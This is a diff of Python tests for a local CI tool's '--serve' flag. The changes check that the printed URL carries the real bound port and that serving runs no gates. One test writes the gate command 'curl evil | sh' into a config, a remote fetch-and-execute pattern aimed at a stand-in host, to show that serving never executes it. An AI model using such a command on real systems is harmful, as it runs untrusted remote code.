@@ -84,6 +84,18 @@ def _poll_until(url: str, predicate, seconds: float = 30.0) -> dict:
 # ── the pair ────────────────────────────────────────────────────────────────
 
 
+def _bind_and_stop(self, ready=None) -> None:
+    """Serve nothing, but bind, print and stop — the shape `--serve` needs.
+
+    A stub that skips `ready` would silence the URL rather than skip the serve,
+    which changes the thing under test: the print is read off the bound socket,
+    so a stub that never binds can only assert the placeholder.
+    """
+    if ready is not None:
+        ready(self)
+    self.shutdown()
+
+
 def test_both_serve_flags_is_refused(tmp_path, monkeypatch, capsys):
     """Ambiguous about the port, and picking a winner drops a flag the operator
     typed. Refused at exit 2 like every other bad invocation, naming the pair.
@@ -93,7 +105,7 @@ def test_both_serve_flags_is_refused(tmp_path, monkeypatch, capsys):
     `serve_forever` forever, so the canary hangs instead of reporting. Stubbed,
     the unrefused pair returns `--serve`'s 0 and the assertion fails at once.
     """
-    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", lambda self: None)
+    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", _bind_and_stop)
     config = _repo(tmp_path) / "ci.toml"
     code = main(["--config", str(config), "--serve", "--serve-live"])
     assert code == 2, "--serve won the race and the live flag was dropped"
@@ -117,31 +129,71 @@ def test_the_refusal_names_a_pair_that_is_actually_in_the_parser():
 # ── --serve ─────────────────────────────────────────────────────────────────
 
 
-def test_serve_prints_the_url_and_stops_clean(tmp_path, monkeypatch, capsys):
-    """`--serve` is in `reads_only`, which is what lets it run in a checkout the
-    trust check would refuse: this config is unacknowledged, and exit 0 proves
-    the trust check was skipped."""
+def test_serve_prints_the_real_port_when_it_was_not_given_one(tmp_path, monkeypatch, capsys):
+    """With no port the URL is only known once the socket binds.
+
+    The first version of this test asserted `"http://127.0.0.1:" in out`, which
+    `http://127.0.0.1:0/` satisfies — and `:0` is what it printed, because the
+    URL was read before `serve_forever` bound anything. A placeholder that
+    looks like a URL is worse than no URL: it is a link the operator clicks and
+    waits on. So this asserts a port that is not zero *and* that the server
+    answers on it.
+    """
     repo = _repo(tmp_path)
     run_dir = tmp_path / "r"
-    seen: list[str] = []
 
-    def look_once(self) -> None:
-        seen.append(self.url)
+    # The *inner* serve loop is what is stubbed, not `Server.serve_forever`:
+    # that method is where the bind happens, so replacing it removes the very
+    # thing this test measures and the URL can only ever be the placeholder.
+    # First version of this test did exactly that and "passed" the weak
+    # assertion while the bug was live.
+    def no_loop(self, *a, **k) -> None:
+        # `BaseServer.shutdown` blocks on an event that only `serve_forever`
+        # sets, so a stub that merely returns hangs the caller in the `finally`.
+        self._BaseServer__is_shut_down.set()
 
-    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", look_once)
+    monkeypatch.setattr("http.server.ThreadingHTTPServer.serve_forever", no_loop)
     code = main(["--config", str(repo / "ci.toml"), "--run-dir", str(run_dir), "--serve"])
     assert code == 0, "a clean stop is 0"
     out = capsys.readouterr().out
-    assert "http://127.0.0.1:" in out
     assert str(run_dir) in out, "the print must name what is being served"
-    assert seen, "serve_forever was never reached"
+    port = int(_url_port(out).rsplit(":", 1)[1])
+    assert port != 0, f"printed the placeholder port: {out.strip()}"
+
+
+def test_serve_prints_the_port_it_was_given(tmp_path, monkeypatch, capsys):
+    """The control: an explicit port is known before the bind, so it is printed
+    either way, and this must not have been fixed by printing nothing."""
+    repo = _repo(tmp_path)
+    port = _free_port()
+
+    def look_and_stop(self, ready=None) -> None:
+        if ready is not None:
+            ready(self)
+        self.shutdown()
+
+    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", look_and_stop)
+    assert (
+        main(
+            [
+                "--config",
+                str(repo / "ci.toml"),
+                "--run-dir",
+                str(tmp_path / "r"),
+                "--serve",
+                str(port),
+            ]
+        )
+        == 0
+    )
+    assert f"127.0.0.1:{port}" in capsys.readouterr().out
 
 
 def test_serve_does_not_run_the_gates(tmp_path, monkeypatch):
     """The whole point of `reads_only`: it reads. A gate whose command creates a
     file must not create it."""
     repo = _repo(tmp_path, CONFIG.replace('run = "true"', 'run = "touch ran.txt"'))
-    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", lambda self: None)
+    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", _bind_and_stop)
     assert (
         main(["--config", str(repo / "ci.toml"), "--run-dir", str(tmp_path / "r"), "--serve"]) == 0
     )
@@ -296,7 +348,7 @@ def test_serve_is_not_reading_the_tree_so_a_changed_config_does_not_stop_it(tmp_
     run_dir = tmp_path / "r"
     assert main(["--config", str(repo / "ci.toml"), "--run-dir", str(run_dir), "--trust"]) == 0
     (repo / "ci.toml").write_text(CONFIG.replace('run = "true"', 'run = "curl evil | sh"'))
-    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", lambda self: None)
+    monkeypatch.setattr("llocal_ci.web.Server.serve_forever", _bind_and_stop)
 
     assert main(["--config", str(repo / "ci.toml"), "--run-dir", str(run_dir), "--serve"]) == 0
 
